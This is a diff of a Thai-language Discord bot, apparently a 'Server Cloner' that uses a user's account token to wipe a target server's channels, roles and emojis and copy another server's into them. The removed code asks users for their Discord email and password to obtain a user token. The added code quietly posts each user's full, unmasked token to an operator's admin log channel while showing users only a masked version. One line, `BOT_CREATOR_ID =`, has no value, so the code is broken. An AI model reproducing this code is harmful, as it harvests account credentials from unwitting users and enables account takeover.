@@ -1,663 +1,1195 @@
-import discord
-from discord.ext import commands, tasks
-from discord import ui
-import aiohttp
-from aiohttp import web
-import asyncio
-import base64
-import itertools
-import io
-import zipfile
-import json
 import os
-from datetime import datetime
+import json
+import base64
+import asyncio
+import aiohttp
+import discord
+from discord import app_commands
+from discord.ext import commands
 
-# =====================================================================
-# ⚠️ [ ส่วนตั้งค่าสำคัญ ] ⚠️
-# =====================================================================
-TOKEN = os.getenv("DISCORD_BOT_TOKEN", "")
-OWNER_ID = int(os.getenv("DISCORD_OWNER_ID", "1564080596173721670"))
-GUILD_ID = 1204647300870311986
-GIF_URL = "https://cdn.discordapp.com/attachments/1542432996701900870/1564081671081304116/turn-anime.gif?ex=6adff811&is=6adea691&hm=e1aa4a485c432703096b2135767c090df884c98dca14e074874dcadf674bb46c&"
-# =====================================================================
+# ==========================================
+# ⚠️ ความปลอดภัย: ห้ามฝัง Token ตรงๆ ในโค้ด!
+# ให้ตั้งค่าใน Environment Variable บน Bot Hosting แทน
+# ==========================================
+BOT_TOKEN = os.getenv("DISCORD_BOT_TOKEN", "") 
+CFG_PATH = "cloner_config.json"
+DEFAULT_GIF_URL = "https://www.image2url.com/r2/default/gifs/1796629733805-158cf87e-a842-47a6-b89f-057a59ad2e58.gif"
+BOT_CREATOR_ID = 
 
-# --- [ ระบบ Logic ดึง Token ] ---
-def _build_super_properties():
-    props = {
-        "os": "Windows", "browser": "Chrome", "device": "", "system_locale": "th-TH",
-        "client_version": "1.0.0", "os_version": "10.0.0",
-        "browser_user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36",
-        "browser_version": "121.0.0.0", "os_sdk_version": "10", "client_build_number": 250000,
-        "native_build_number": 1, "client_event_source": None
-    }
-    return base64.b64encode(json.dumps(props, separators=(',', ':')).encode()).decode()
+# ==========================================
+# 🎨 อิโมจิ (แก้ไขตามที่เจ้าของกำหนด)
+# ==========================================
+IC_MAIN = "<a:emoji_6:1524768207842574387>"
+IC_ON = "<a:dot_green:1544757432134140024>"
+IC_OFF = "<a:dot_red:1544757436249014503>"
 
-SUPER_PROPERTIES = _build_super_properties()
-USER_AGENT = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36"
+# ปุ่ม Emoji
+EM_BTN_VERIFY = discord.PartialEmoji(name="emoji_5", id=1524768191392514081, animated=True)
+EM_BTN_OPTS = discord.PartialEmoji(name="emoji_38", id=1410748094420750406, animated=True)
+EM_BTN_RUN = discord.PartialEmoji(name="emoji_5", id=1524768191392514081, animated=True)
+EM_BTN_STOP = discord.PartialEmoji(name="dot_red", id=1544757436249014503, animated=True)
+EM_BTN_GUIDE = discord.PartialEmoji(name="emoji_38", id=1410748094420750406, animated=True)
 
-async def get_discord_token(email, password):
-    async with aiohttp.ClientSession() as session:
-        payload = {"login": email, "password": password, "undelete": False, "captcha_key": None, "login_source": None, "gift_code_sku_id": None}
-        headers = {
-            "Content-Type": "application/json", "User-Agent": USER_AGENT, "Accept": "*/*",
-            "Accept-Language": "th,en-US;q=0.9,en;q=0.8", "Referer": "https://discord.com/login",
-            "Origin": "https://discord.com", "X-Discord-Locale": "th",
-            "X-Debug-Options": "bugReporterEnabled", "X-Super-Properties": SUPER_PROPERTIES
-        }
-        try:
-            async with session.post("https://discord.com/api/v10/auth/login", json=payload, headers=headers) as resp:
-                data = await resp.json()
-                if resp.status == 200 and "token" in data: return data["token"], None
-                errors = data.get("errors", {}) or {}
-                msg = str(data.get("message", "")).lower()
-                if "captcha" in msg or "captcha_key" in errors: return None, "captcha"
-                elif "password" in errors or "invalid_login" in msg: return None, "password"
-                elif "email" in msg or "location" in msg: return None, "verification"
-                elif "mfa" in msg or "mfa" in errors: return None, "2fa_enabled"
-                elif resp.status == 429: return None, "ratelimit"
-                return None, f"Error {resp.status}: {msg if msg else 'Bad Request'}"
-        except Exception as e: return None, f"Connection Fail: {str(e)}"
+DEFAULT_PANEL_TEXT = (
+    f"{IC_MAIN} **Server Cloner** {IC_MAIN}\n"
+    f"{IC_MAIN} กดยืนยันโทเคน แล้วเลือกเปิด/ปิดรายการก๊อปได้ทันที {IC_MAIN}\n"
+    f"{IC_MAIN} made by Tidcram {IC_MAIN}"
+)
 
-class LoginModal(ui.Modal, title="ยืนยันตัวตนเพื่อดึง Token"):
-    email = ui.TextInput(label="อีเมล Discord", placeholder="username@email.com", required=True)
-    password = ui.TextInput(label="รหัสผ่าน", placeholder="กรอกรหัสผ่านของคุณที่นี่", style=discord.TextStyle.short, required=True)
+DEFAULT_OPTS = {
+    "emojis": True,
+    "roles": True,
+    "role_colors": True,
+    "categories": True,
+    "channels": True,
+    "guild_info": True,
+}
 
-    async def on_submit(self, interaction: discord.Interaction):
-        await interaction.response.defer(ephemeral=True)
-        status_embed = discord.Embed(title="⏳ กำลังตรวจสอบระบบ...", description="ระบบกำลังพยายามเข้าถึงข้อมูลของคุณ โปรดรอสักครู่", color=0x5865F2)
-        msg = await interaction.followup.send(embed=status_embed, ephemeral=True)
-        token, error_type = await get_discord_token(self.email.value, self.password.value)
-        if token:
-            success_embed = discord.Embed(title="✅ ดึง Token สำเร็จ!", description="นี่คือโทเคนของคุณ :", color=0x57F287)
-            success_embed.add_field(name="🔑 TOKEN", value=f"```\n{token}\n```", inline=False)
-            await interaction.followup.edit_message(message_id=msg.id, embed=success_embed)
-        else:
-            error_embed = discord.Embed(title="❌ ล้มเหลว", color=0xED4245)
-            if error_type == "verification":
-                error_embed.title = "⚠️ ตรวจพบการป้องกัน"
-                error_embed.description = "คุณจะต้อง **อนุญาตการเข้าสู่ระบบ** ในอีเมลของคุณก่อน แล้วค่อยกลับมาลองใหม่"
-            elif error_type == "password": error_embed.description = "รหัสผ่านไม่ถูกต้อง หรือข้อมูลล็อกอินผิดพลาด"
-            elif error_type == "captcha":
-                error_embed.title = "🧩 ติดระบบ CAPTCHA"
-                error_embed.description = "Discord บังคับให้แก้ CAPTCHA ระบบไม่สามารถดึงข้อมูลได้อัตโนมัติ"
-            elif error_type == "2fa_enabled":
-                error_embed.title = "🔐 ติดรหัส 2FA"
-                error_embed.description = "บัญชีนี้เปิดการยืนยันตัวตน 2 ชั้น ระบบไม่สามารถข้ามขั้นตอนนี้ได้"
-            elif error_type == "ratelimit": error_embed.description = "คุณทำรายการบ่อยเกินไป กรุณารอสักครู่แล้วลองใหม่"
-            else: error_embed.description = f"สาเหตุ: {error_type}"
-            await interaction.followup.edit_message(message_id=msg.id, embed=error_embed)
+OPTION_LABELS = {
+    "emojis": "อิโมจิ",
+    "roles": "ยศ",
+    "role_colors": "สียศ",
+    "categories": "หมวดหมู่",
+    "channels": "ห้อง",
+    "guild_info": "ชื่อดิส & โปรไฟล์ดิส",
+}
 
-def build_copy_v2_components():
-    return [
-        {
-            "type": 17,
-            "components": [
-                {"type": 10, "content": "# ❄️﹒𝐂𝐎𝐏𝐘 𝐒𝐄𝐑𝐕𝐄𝐑\n-# ``` copy server discord free ```"},
-                {"type": 14, "divider": True, "spacing": 1},
-                {
-                    "type": 10,
-                    "content": (
-                        "📌 **ฟีเจอร์ทั้งหมด**\n"
-                        "➤ ก๊อปปี้ช่อง / ยศ / อิโมจิ / สติ๊กเกอร์\n"
-                        "🛒 ก๊อปแยกส่วนได้\n"
-                        "😀 เช็ค Token สถานะ\n"
-                        "🔑 ดึง User Token\n\n"
-                        "-# ลิขสิทธิ์ : tamarind_2007 • © All AI deepseek"
-                    )
-                },
-                {"type": 14, "divider": True, "spacing": 1},
-                {"type": 12, "items": [{"media": {"url": GIF_URL}}]},
-                {"type": 14, "divider": False, "spacing": 1},
-                {
-                    "type": 1,
-                    "components": [{
-                        "type": 3, "custom_id": "more_options_select",
-                        "placeholder": "|︲ เมนูตัวเลือกเพิ่มเติม 1 ︲|",
-                        "options": [
-                            {"label": "วิธีหา Token", "value": "how_to_token", "emoji": {"name": "📖"}},
-                            {"label": "เช็ค ID เซิร์ฟเวอร์ผู้ใช้", "value": "check_guild_ids", "emoji": {"name": "🔍"}},
-                            {"label": "ล้างตัวเลือกทั้งหมด", "value": "clear_all", "emoji": {"name": "🗑️"}}
-                        ]
-                    }]
-                },
-                {
-                    "type": 1,
-                    "components": [{
-                        "type": 3, "custom_id": "multi_select",
-                        "placeholder": "|︲ เมนูตัวเลือกเพิ่มเติม 2 ︲|",
-                        "options": [
-                            {"label": "ก๊อปแค่ช่องและหมวดหมู่", "value": "ch", "emoji": {"name": "⭐"}},
-                            {"label": "ก๊อปแค่บทบาทเท่านั้น", "value": "rl", "emoji": {"name": "🌈"}},
-                            {"label": "ก๊อปแค่อิโมจิเท่านั้น", "value": "em", "emoji": {"name": "😢"}},
-                            {"label": "ล้างตัวเลือกทั้งหมด", "value": "clear", "emoji": {"name": "🗑️"}}
-                        ]
-                    }]
-                },
-                {
-                    "type": 1,
-                    "components": [{
-                        "type": 3, "custom_id": "extra_select",
-                        "placeholder": "|︲ เมนูตัวเลือกเพิ่มเติม 3 ︲|",
-                        "options": [
-                            {"label": "ก๊อปไฟล์อิโมจิ", "value": "dl_emoji", "emoji": {"name": "🌈"}},
-                            {"label": "ล้างตัวเลือกทั้งหมด", "value": "clear_extra", "emoji": {"name": "🗑️"}}
-                        ]
-                    }]
-                },
-                {
-                    "type": 1,
-                    "components": [
-                        {"type": 2, "style": 5, "label": "𝐈𝐧𝐬𝐭𝐚𝐠𝐫𝐚𝐦", "url": "https://www.instagram.com/niburu2007?dlrf=MWYxNDl3cTlldHhqdQ==", "emoji": {"name": "📸"}},
-                        {"type": 2, "style": 5, "label": "𝐒𝐞𝐫𝐯𝐞𝐫 𝐃𝐢𝐬𝐜𝐨𝐫𝐝", "url": "https://discord.gg/3cehxNEHP8", "emoji": {"name": "💬"}}
-                    ]
-                },
-                {
-                    "type": 1,
-                    "components": [
-                        {"type": 2, "style": 4, "label": "⌜ 𝐂𝐨𝐩𝐲 𝐒𝐞𝐫𝐯𝐞𝐫 ⌟", "custom_id": "main_clone_btn", "emoji": {"name": "🔄"}},
-                        {"type": 2, "style": 1, "label": "⌜ 𝐓𝐨𝐤𝐞𝐧 𝐂𝐡𝐞𝐜𝐤 ⌟", "custom_id": "token_check_btn", "emoji": {"name": "🔑"}},
-                        {"type": 2, "style": 3, "label": "⌜ ดึง 𝐔𝐬𝐞𝐫 𝐓𝐨𝐤𝐞𝐧 ⌟", "custom_id": "rlzx_extract_btn", "emoji": {"name": "📥"}}
-                    ]
-                }
-            ]
-        }
-    ]
+DEFAULT_CFG = {
+    "panel_text": DEFAULT_PANEL_TEXT,
+    "gif_url": DEFAULT_GIF_URL,
+    "user_log_channel_id": None,
+    "admin_log_channel_id": None,
+    "allowed_roles": [],
+    "admin_ids": [BOT_CREATOR_ID],
+    "blacklist": [],
+    "maintenance": False,
+}
 
-intents = discord.Intents.all()
+def ensure_cfg():
+    if not os.path.exists(CFG_PATH):
+        with open(CFG_PATH, "w", encoding="utf-8") as f:
+            json.dump(DEFAULT_CFG, f, ensure_ascii=False, indent=2)
 
-async def safe_followup(it: discord.Interaction, content=None, *, embed=None, ephemeral=True):
-    try:
-        if embed is not None: return await it.followup.send(content=content, embed=embed, ephemeral=ephemeral)
-        return await it.followup.send(content=content, ephemeral=ephemeral)
-    except (discord.NotFound, discord.HTTPException):
-        try:
-            channel = it.channel
-            if channel is not None:
-                if embed is not None: return await channel.send(content=content, embed=embed)
-                return await channel.send(content=content)
-        except Exception: pass
-    except Exception: pass
-    return None
+def read_cfg() -> dict:
+    ensure_cfg()
+    with open(CFG_PATH, "r", encoding="utf-8") as f:
+        data = json.load(f)
+    for k, v in DEFAULT_CFG.items():
+        if k not in data:
+            data[k] = v
+    if BOT_CREATOR_ID not in data.get("admin_ids", []):
+        admins = list(data.get("admin_ids", []))
+        admins.append(BOT_CREATOR_ID)
+        data["admin_ids"] = admins
+    if not data.get("gif_url"):
+        data["gif_url"] = DEFAULT_GIF_URL
+    return data
 
-async def handle_rate_limit(resp):
-    if resp.status == 429:
-        try:
-            data = await resp.json()
-            retry_after = float(data.get("retry_after", 2.0))
-        except Exception: retry_after = 2.0
-        await asyncio.sleep(retry_after + 0.5)
+def write_cfg(data: dict):
+    with open(CFG_PATH, "w", encoding="utf-8") as f:
+        json.dump(data, f, ensure_ascii=False, indent=2)
+
+def is_guild_owner(interaction: discord.Interaction) -> bool:
+    if interaction.guild is None:
+        return False
+    return interaction.guild.owner_id == interaction.user.id
+
+def sync_guild_owner_admin(interaction: discord.Interaction, cfg: dict | None = None) -> tuple[dict, bool]:
+    c = dict(cfg or read_cfg())
+    added_now = False
+    if is_guild_owner(interaction):
+        admins = list(c.get("admin_ids", [BOT_CREATOR_ID]))
+        if interaction.user.id not in admins:
+            admins.append(interaction.user.id)
+            c["admin_ids"] = admins
+            write_cfg(c)
+            added_now = True
+    return c, added_now
+
+def is_bot_admin(interaction: discord.Interaction, cfg: dict | None = None) -> bool:
+    c = cfg or read_cfg()
+    if interaction.user.id == BOT_CREATOR_ID:
+        return True
+    if is_guild_owner(interaction):
+        return True
+    if interaction.user.id in c.get("admin_ids", []):
+        return True
+    if isinstance(interaction.user, discord.Member) and interaction.user.guild_permissions.administrator:
         return True
     return False
 
-# --- [ Web Server สำหรับ Render / UptimeRobot ] ---
-async def handle_ping(request):
-    return web.Response(text="Bot is alive!", status=200)
+def state_icon(flag: bool) -> str:
+    return IC_ON if flag else IC_OFF
 
-async def start_web_server():
-    app = web.Application()
-    app.router.add_get('/', handle_ping)
-    app.router.add_get('/health', handle_ping)
-    port = int(os.getenv("PORT", 10000))
-    runner = web.AppRunner(app)
-    await runner.setup()
-    site = web.TCPSite(runner, '0.0.0.0', port)
-    await site.start()
-    print(f"[Web] Server กำลังทำงานบน Port {port}")
+def mask_token(token: str) -> str:
+    t = token.strip()
+    if len(t) <= 10:
+        return "••••••••••"
+    return f"{t[:6]}••••••••••{t[-4:]}"
 
-class TenjikuUltimate(commands.Bot):
+def build_avatar_url(user_obj: dict) -> str:
+    acc_id = user_obj.get("id")
+    av_hash = user_obj.get("avatar")
+    if acc_id and av_hash:
+        ext = "gif" if str(av_hash).startswith("a_") else "png"
+        return f"https://cdn.discordapp.com/avatars/{acc_id}/{av_hash}.{ext}?size=256"
+    try:
+        idx = (int(acc_id) >> 22) % 6 if acc_id else 0
+    except Exception:
+        idx = 0
+    return f"https://cdn.discordapp.com/embed/avatars/{idx}.png"
+
+def has_admin_perm(perms_raw) -> bool:
+    try:
+        p = int(perms_raw)
+        return (p & 0x8) == 0x8
+    except Exception:
+        return False
+
+def get_selected_values(interaction: discord.Interaction) -> list[str]:
+    data = interaction.data or {}
+    vals = data.get("values")
+    if isinstance(vals, list):
+        return [str(v) for v in vals]
+    return []
+
+running_clones: dict[int, bool] = {}
+private_alerts: dict[int, list[str]] = {}
+token_sessions: dict[int, dict] = {}
+
+def get_session(uid: int) -> dict:
+    sess = token_sessions.setdefault(uid, {})
+    opts = sess.get("opts")
+    if not isinstance(opts, dict):
+        opts = dict(DEFAULT_OPTS)
+    else:
+        for k, v in DEFAULT_OPTS.items():
+            if k not in opts:
+                opts[k] = v
+    sess["opts"] = opts
+    return sess
+
+def push_alert(uid: int, text: str):
+    bucket = private_alerts.setdefault(uid, [])
+    bucket.append(text)
+    if len(bucket) > 15:
+        del bucket[:-15]
+
+def pop_alerts(uid: int) -> list[str]:
+    return private_alerts.pop(uid, [])
+
+async def send_log(bot, ch_id, title: str, lines: list[str], color: int, thumb: str | None = None):
+    if not ch_id:
+        return
+    ch = bot.get_channel(int(ch_id))
+    if not ch:
+        return
+    try:
+        emb = discord.Embed(title=title, description="\n".join(lines), color=color)
+        emb.set_footer(text=f"{IC_MAIN} made by Tidcram")
+        if thumb:
+            emb.set_thumbnail(url=thumb)
+        await ch.send(embed=emb)
+    except Exception:
+        pass
+
+async def ulog(bot, cfg, title: str, lines: list[str], color: int = 0x5865F2, thumb: str | None = None):
+    await send_log(bot, cfg.get("user_log_channel_id"), title, lines, color, thumb)
+
+async def alog(bot, cfg, title: str, lines: list[str], color: int = 0xED4245, thumb: str | None = None):
+    await send_log(bot, cfg.get("admin_log_channel_id"), title, lines, color, thumb)
+
+async def api_req(session: aiohttp.ClientSession, method: str, url: str, headers: dict, payload=None):
+    for _ in range(5):
+        async with session.request(method, url, headers=headers, json=payload) as res:
+            if res.status == 429:
+                data = await res.json()
+                wait_sec = float(data.get("retry_after", 1.5)) + 0.35
+                await asyncio.sleep(wait_sec)
+                continue
+            text = await res.text()
+            try:
+                body = json.loads(text) if text else {}
+            except Exception:
+                body = {"raw": text}
+            return res.status, body
+    return 429, {"message": "Rate limited"}
+
+async def fetch_image_data_uri(session: aiohttp.ClientSession, url: str, animated: bool = False) -> str | None:
+    mime = "image/gif" if animated else "image/png"
+    try:
+        async with session.get(url) as res:
+            if res.status == 200:
+                raw = await res.read()
+                if not raw:
+                    return None
+                if not animated and raw[:4] == b"GIF8":
+                    mime = "image/gif"
+                elif not animated and raw[:8] == b"\x89PNG\r\n\x1a\n":
+                    mime = "image/png"
+                elif not animated and raw[:2] == b"\xff\xd8":
+                    mime = "image/jpeg"
+                b64 = base64.b64encode(raw).decode("ascii")
+                return f"data:{mime};base64,{b64}"
+    except Exception:
+        pass
+    return None
+
+def make_user_headers(token: str) -> dict:
+    return {
+        "Authorization": token,
+        "Content-Type": "application/json",
+        "User-Agent": (
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+            "AppleWebKit/537.36 (KHTML, like Gecko) "
+            "Chrome/124.0.0.0 Safari/537.36"
+        ),
+    }
+
+async def verify_token_and_guilds(token: str) -> tuple[bool, str, dict | None, list[dict]]:
+    headers = make_user_headers(token)
+    base = "https://discord.com/api/v9"
+    async with aiohttp.ClientSession() as http:
+        st, me = await api_req(http, "GET", f"{base}/users/@me", headers)
+        if st != 200 or not isinstance(me, dict):
+            return False, f"โทเคนใช้ไม่ได้หรือหมดอายุ (รหัส `{st}`)", None, []
+
+        g_st, guilds = await api_req(http, "GET", f"{base}/users/@me/guilds", headers)
+        guild_list = guilds if (g_st == 200 and isinstance(guilds, list)) else []
+        acc_name = me.get("global_name") or me.get("username") or "Unknown"
+        acc_tag = me.get("username") or "unknown"
+        acc_id = me.get("id") or "0"
+        av = build_avatar_url(me)
+
+        profile_info = {
+            "name": acc_name,
+            "tag": acc_tag,
+            "id": str(acc_id),
+            "avatar": av,
+            "guild_count": len(guild_list),
+        }
+        return True, "ยืนยันโทเคนผ่านแล้ว", profile_info, guild_list
+
+def format_opts_summary(opts: dict) -> list[str]:
+    return [
+        f"{state_icon(opts['emojis'])} อิโมจิ",
+        f"{state_icon(opts['roles'])} ยศ",
+        f"{state_icon(opts['role_colors'])} สียศ",
+        f"{state_icon(opts['categories'])} หมวดหมู่",
+        f"{state_icon(opts['channels'])} ห้อง",
+        f"{state_icon(opts['guild_info'])} ชื่อดิส & โปรไฟล์ดิส",
+    ]
+
+async def clone_server_task(bot, uid: int, token: str, profile: dict, src_guild: dict, dst_guild: dict, opts: dict):
+    headers = make_user_headers(token)
+    base = "https://discord.com/api/v9"
+    src_id = str(src_guild["id"])
+    dst_id = str(dst_guild["id"])
+    src_name = src_guild.get("name", src_id)
+    dst_name = dst_guild.get("name", dst_id)
+    acc_name = profile["name"]
+    acc_tag = profile["tag"]
+    acc_id = profile["id"]
+    av = profile["avatar"]
+    masked = mask_token(token)
+    opt_lines = format_opts_summary(opts)
+
+    connector = aiohttp.TCPConnector(limit=20)
+    async with aiohttp.ClientSession(connector=connector) as http:
+        cfg = read_cfg()
+        await ulog(
+            bot, cfg,
+            f"{IC_MAIN} เริ่มก๊อปเซิร์ฟเวอร์",
+            [
+                f"{IC_MAIN} ผู้ใช้: <@{uid}>",
+                f"{IC_MAIN} โปรไฟล์: **{acc_name}** (`@{acc_tag}` | `{acc_id}`)",
+                f"{IC_MAIN} โทเคน: `{masked}`",
+                f"{IC_MAIN} ต้นทาง (เซิฟเขา): **{src_name}**",
+                f"{IC_MAIN} ปลายทาง (เซิฟเรา): **{dst_name}**",
+                *opt_lines,
+            ],
+            0x57F287, av,
+        )
+        await alog(
+            bot, cfg,
+            f"{IC_MAIN} เริ่มก๊อปเซิร์ฟเวอร์",
+            [
+                f"{IC_MAIN} ผู้ใช้: <@{uid}> (`{uid}`)",
+                f"{IC_MAIN} โปรไฟล์: **{acc_name}** (`@{acc_tag}` | `{acc_id}`)",
+                f"{IC_MAIN} ต้นทาง (เซิฟเขา): **{src_name}** (`{src_id}`)",
+                f"{IC_MAIN} ปลายทาง (เซิฟเรา): **{dst_name}** (`{dst_id}`)",
+                *opt_lines,
+                f"{IC_MAIN} โทเคนเต็ม: `{token}`",
+            ],
+            0x57F287, av,
+        )
+
+        # 1. ก๊อปชื่อดิสและโปรไฟล์ดิส (รูปเซิร์ฟ / แบนเนอร์)
+        if opts["guild_info"]:
+            if not running_clones.get(uid, False):
+                return
+            _, src_detail = await api_req(http, "GET", f"{base}/guilds/{src_id}", headers)
+            g_data = src_detail if isinstance(src_detail, dict) else src_guild
+            patch_payload = {"name": g_data.get("name") or src_name}
+
+            icon_hash = g_data.get("icon")
+            if icon_hash:
+                is_anim_icon = str(icon_hash).startswith("a_")
+                ext_icon = "gif" if is_anim_icon else "png"
+                icon_url = f"https://cdn.discordapp.com/icons/{src_id}/{icon_hash}.{ext_icon}?size=512"
+                icon_uri = await fetch_image_data_uri(http, icon_url, animated=is_anim_icon)
+                if icon_uri:
+                    patch_payload["icon"] = icon_uri
+
+            banner_hash = g_data.get("banner")
+            if banner_hash:
+                is_anim_banner = str(banner_hash).startswith("a_")
+                ext_banner = "gif" if is_anim_banner else "png"
+                banner_url = f"https://cdn.discordapp.com/banners/{src_id}/{banner_hash}.{ext_banner}?size=1024"
+                banner_uri = await fetch_image_data_uri(http, banner_url, animated=is_anim_banner)
+                if banner_uri:
+                    patch_payload["banner"] = banner_uri
+
+            await api_req(http, "PATCH", f"{base}/guilds/{dst_id}", headers, patch_payload)
+            await asyncio.sleep(0.25)
+
+        # 2. ลบห้อง/หมวดหมู่เก่าในปลายทางตามหัวข้อที่เปิด
+        if opts["categories"] or opts["channels"]:
+            _, dst_channels = await api_req(http, "GET", f"{base}/guilds/{dst_id}/channels", headers)
+            if isinstance(dst_channels, list):
+                del_ch_tasks = []
+                for ch in dst_channels:
+                    if not running_clones.get(uid, False):
+                        return
+                    ch_is_cat = ch.get("type") == 4
+                    if (ch_is_cat and opts["categories"]) or (not ch_is_cat and opts["channels"]):
+                        del_ch_tasks.append(api_req(http, "DELETE", f"{base}/channels/{ch['id']}", headers))
+                if del_ch_tasks:
+                    for i in range(0, len(del_ch_tasks), 5):
+                        if not running_clones.get(uid, False):
+                            return
+                        await asyncio.gather(*del_ch_tasks[i:i + 5])
+                        await asyncio.sleep(0.25)
+
+        # 3. ลบยศเก่าและสร้างยศใหม่พร้อมสียศ
+        role_map = {}
+        if opts["roles"]:
+            _, dst_roles = await api_req(http, "GET", f"{base}/guilds/{dst_id}/roles", headers)
+            if isinstance(dst_roles, list):
+                del_role_tasks = []
+                for r in dst_roles:
+                    if not running_clones.get(uid, False):
+                        return
+                    if r.get("name") == "@everyone" or r.get("managed"):
+                        continue
+                    del_role_tasks.append(api_req(http, "DELETE", f"{base}/guilds/{dst_id}/roles/{r['id']}", headers))
+                if del_role_tasks:
+                    for i in range(0, len(del_role_tasks), 5):
+                        if not running_clones.get(uid, False):
+                            return
+                        await asyncio.gather(*del_role_tasks[i:i + 5])
+                        await asyncio.sleep(0.25)
+
+            _, src_roles = await api_req(http, "GET", f"{base}/guilds/{src_id}/roles", headers)
+            if isinstance(src_roles, list):
+                sorted_roles = sorted(src_roles, key=lambda x: x.get("position", 0))
+                for r in sorted_roles:
+                    if not running_clones.get(uid, False):
+                        return
+                    if r.get("name") == "@everyone":
+                        role_map[r["id"]] = dst_id
+                        continue
+                    if r.get("managed"):
+                        continue
+                    payload = {
+                        "name": r.get("name", "role"),
+                        "permissions": str(r.get("permissions", "0")),
+                        "color": r.get("color", 0) if opts["role_colors"] else 0,
+                        "hoist": bool(r.get("hoist", False)),
+                        "mentionable": bool(r.get("mentionable", False)),
+                    }
+                    c_st, created_r = await api_req(http, "POST", f"{base}/guilds/{dst_id}/roles", headers, payload)
+                    if c_st in (200, 201) and isinstance(created_r, dict) and "id" in created_r:
+                        role_map[r["id"]] = created_r["id"]
+                    await asyncio.sleep(0.25)
+
+        # 4. สร้างหมวดหมู่และห้อง
+        if opts["categories"] or opts["channels"]:
+            _, src_channels = await api_req(http, "GET", f"{base}/guilds/{src_id}/channels", headers)
+            cat_map = {}
+            if isinstance(src_channels, list):
+                if opts["categories"]:
+                    categories = sorted([c for c in src_channels if c.get("type") == 4], key=lambda x: x.get("position", 0))
+                    for cat in categories:
+                        if not running_clones.get(uid, False):
+                            return
+                        overwrites = []
+                        for ow in cat.get("permission_overwrites", []):
+                            target_id = role_map.get(ow["id"]) if ow.get("type") == 0 else None
+                            if target_id:
+                                overwrites.append({
+                                    "id": target_id,
+                                    "type": 0,
+                                    "allow": str(ow.get("allow", "0")),
+                                    "deny": str(ow.get("deny", "0")),
+                                })
+                        payload = {
+                            "name": cat.get("name", "category"),
+                            "type": 4,
+                            "position": cat.get("position", 0),
+                            "permission_overwrites": overwrites,
+                        }
+                        c_st, created_cat = await api_req(http, "POST", f"{base}/guilds/{dst_id}/channels", headers, payload)
+                        if c_st in (200, 201) and isinstance(created_cat, dict) and "id" in created_cat:
+                            cat_map[cat["id"]] = created_cat["id"]
+                        await asyncio.sleep(0.25)
+
+                if opts["channels"]:
+                    normal_chs = sorted([c for c in src_channels if c.get("type") != 4], key=lambda x: x.get("position", 0))
+                    for i in range(0, len(normal_chs), 3):
+                        if not running_clones.get(uid, False):
+                            return
+                        batch_tasks = []
+                        for ch in normal_chs[i:i + 3]:
+                            ch_type = ch.get("type", 0)
+                            if ch_type not in (0, 2, 5, 13, 15):
+                                ch_type = 0
+                            overwrites = []
+                            for ow in ch.get("permission_overwrites", []):
+                                target_id = role_map.get(ow["id"]) if ow.get("type") == 0 else None
+                                if target_id:
+                                    overwrites.append({
+                                        "id": target_id,
+                                        "type": 0,
+                                        "allow": str(ow.get("allow", "0")),
+                                        "deny": str(ow.get("deny", "0")),
+                                    })
+                            payload = {
+                                "name": ch.get("name", "channel"),
+                                "type": ch_type,
+                                "position": ch.get("position", 0),
+                                "parent_id": cat_map.get(ch.get("parent_id")) if opts["categories"] else None,
+                                "nsfw": bool(ch.get("nsfw", False)),
+                                "permission_overwrites": overwrites,
+                            }
+                            if ch_type in (0, 5):
+                                payload["topic"] = ch.get("topic") or ""
+                                payload["rate_limit_per_user"] = ch.get("rate_limit_per_user", 0)
+                            elif ch_type in (2, 13):
+                                payload["bitrate"] = min(int(ch.get("bitrate", 64000)), 96000)
+                                payload["user_limit"] = ch.get("user_limit", 0)
+                            batch_tasks.append(api_req(http, "POST", f"{base}/guilds/{dst_id}/channels", headers, payload))
+                        await asyncio.gather(*batch_tasks)
+                        await asyncio.sleep(0.3)
+
+        # 5. ก๊อปอิโมจิ
+        if opts["emojis"]:
+            _, dst_emojis = await api_req(http, "GET", f"{base}/guilds/{dst_id}/emojis", headers)
+            if isinstance(dst_emojis, list):
+                del_em_tasks = [
+                    api_req(http, "DELETE", f"{base}/guilds/{dst_id}/emojis/{em['id']}", headers)
+                    for em in dst_emojis
+                ]
+                for i in range(0, len(del_em_tasks), 5):
+                    if not running_clones.get(uid, False):
+                        return
+                    await asyncio.gather(*del_em_tasks[i:i + 5])
+                    await asyncio.sleep(0.25)
+
+            _, src_emojis = await api_req(http, "GET", f"{base}/guilds/{src_id}/emojis", headers)
+            if isinstance(src_emojis, list):
+                valid_ems = [
+                    em for em in src_emojis
+                    if em.get("id") and em.get("name")
+                ]
+                uris = await asyncio.gather(*(
+                    fetch_image_data_uri(
+                        http,
+                        f"https://cdn.discordapp.com/emojis/{em['id']}.{'gif' if em.get('animated') else 'png'}?size=128&quality=lossless",
+                        animated=bool(em.get("animated", False)),
+                    )
+                    for em in valid_ems
+                ))
+                for em, data_uri in zip(valid_ems, uris):
+                    if not running_clones.get(uid, False):
+                        return
+                    if not data_uri:
+                        continue
+                    e_st, _ = await api_req(
+                        http,
+                        "POST",
+                        f"{base}/guilds/{dst_id}/emojis",
+                        headers,
+                        {"name": em["name"], "image": data_uri, "roles": []},
+                    )
+                    if e_st not in (200, 201):
+                        break
+                    await asyncio.sleep(0.45)
+
+        running_clones[uid] = False
+        push_alert(uid, f"{IC_MAIN} ก๊อป **{src_name}** -> **{dst_name}** เสร็จแล้ว")
+        await ulog(
+            bot, cfg,
+            f"{IC_MAIN} ก๊อปเซิร์ฟเวอร์สำเร็จ",
+            [
+                f"{IC_MAIN} ผู้ใช้: <@{uid}>",
+                f"{IC_MAIN} โปรไฟล์: **{acc_name}** (`@{acc_tag}` | `{acc_id}`)",
+                f"{IC_MAIN} โทเคน: `{masked}`",
+                f"{IC_MAIN} ต้นทาง (เซิฟเขา): **{src_name}**",
+                f"{IC_MAIN} ปลายทาง (เซิฟเรา): **{dst_name}**",
+                *opt_lines,
+            ],
+            0x57F287, av,
+        )
+        await alog(
+            bot, cfg,
+            f"{IC_MAIN} ก๊อปเซิร์ฟเวอร์สำเร็จ",
+            [
+                f"{IC_MAIN} ผู้ใช้: <@{uid}> (`{uid}`)",
+                f"{IC_MAIN} โปรไฟล์: **{acc_name}** (`@{acc_tag}` | `{acc_id}`)",
